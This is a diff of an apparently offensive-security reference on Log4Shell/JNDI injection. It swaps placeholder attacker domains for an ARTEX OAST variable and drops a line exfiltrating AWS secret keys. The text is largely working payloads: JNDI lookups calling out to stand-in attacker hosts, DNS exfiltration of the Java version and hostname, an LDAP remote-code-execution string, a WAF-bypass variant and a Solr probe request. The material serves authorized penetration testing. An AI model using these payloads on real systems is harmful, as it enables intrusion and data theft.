@@ -127,17 +127,16 @@ ${jndi:ldap://attacker.com/x}
 
 **Any logged string** containing this pattern triggers the vulnerability — User-Agent, form fields, HTTP headers, URL paths, error messages.
 
-### Detection Payloads
+### Detection Payloads (via ARTEX `listener_start` / `oast_token` `${OAST_DOMAIN}`)
 
 ```text
-${jndi:ldap://TOKEN.collab.net/a}
-${jndi:dns://TOKEN.collab.net}
-${jndi:rmi://TOKEN.collab.net/a}
+${jndi:ldap://${OAST_DOMAIN}/a}
+${jndi:dns://${OAST_DOMAIN}}
+${jndi:rmi://${OAST_DOMAIN}/a}
 
-# Exfiltrate environment info via DNS:
-${jndi:ldap://${sys:java.version}.TOKEN.collab.net}
-${jndi:ldap://${env:AWS_SECRET_ACCESS_KEY}.TOKEN.collab.net}
-${jndi:ldap://${hostName}.TOKEN.collab.net}
+# Exfiltrate environment info via DNS (within authorized scope):
+${jndi:ldap://${sys:java.version}.${OAST_DOMAIN}}
+${jndi:ldap://${hostName}.${OAST_DOMAIN}}
 ```
 
 ### WAF Bypass Variants
@@ -169,9 +168,9 @@ If the application concatenates log entries before re-processing (e.g., aggregat
 ### Real-World Case: Solr Log4Shell
 
 ```bash
-# Confirm via DNSLog — Solr admin cores API:
-GET /solr/admin/cores?action=${jndi:ldap://${sys:java.version}.TOKEN.dnslog.cn}
-# DNS hit with Java version = confirmed Log4Shell in Solr
+# Confirm via ARTEX OAST (${OAST_DOMAIN} from oast_token / listener_start) — Solr admin cores API:
+GET /solr/admin/cores?action=${jndi:ldap://${sys:java.version}.${OAST_DOMAIN}}
+# Check listener_sessions for DNS hit with Java version = confirmed Log4Shell in Solr
 ```
 
 ### Injection Points to Test
@@ -227,11 +226,11 @@ CALL EXEC('id');
 
 ```
 Suspected JNDI injection point?
-├── Send DNS-only probe: ${jndi:dns://TOKEN.collab.net}
-│   └── DNS hit? → Confirmed JNDI evaluation
+├── Send DNS-only probe via ARTEX oast_token: ${jndi:dns://${OAST_DOMAIN}}
+│   └── Hit in listener_sessions? → Confirmed JNDI evaluation
 │
 ├── Determine JDK version:
-│   └── ${jndi:ldap://${sys:java.version}.TOKEN.collab.net}
+│   └── ${jndi:ldap://${sys:java.version}.${OAST_DOMAIN}}
 │
 ├── JDK < 8u191?
 │   ├── Start marshalsec LDAP server with remote class
@@ -251,14 +250,14 @@ Suspected JNDI injection point?
 ## 8. QUICK REFERENCE
 
 ```text
-# Safe confirmation (DNS only):
-${jndi:dns://TOKEN.collab.net}
+# Safe confirmation (DNS only, via ARTEX oast_token / listener_start):
+${jndi:dns://${OAST_DOMAIN}}
 
-# LDAP RCE (JDK < 8u191):
-${jndi:ldap://ATTACKER:1389/Exploit}
+# LDAP RCE (JDK < 8u191, authorized target/listener):
+${jndi:ldap://${OAST_DOMAIN}:1389/Exploit}
 
 # Version exfiltration:
-${jndi:ldap://${sys:java.version}.TOKEN.collab.net}
+${jndi:ldap://${sys:java.version}.${OAST_DOMAIN}}
 
 # Log4Shell with WAF bypass:
 ${${lower:j}ndi:${lower:l}dap://ATTACKER/x}
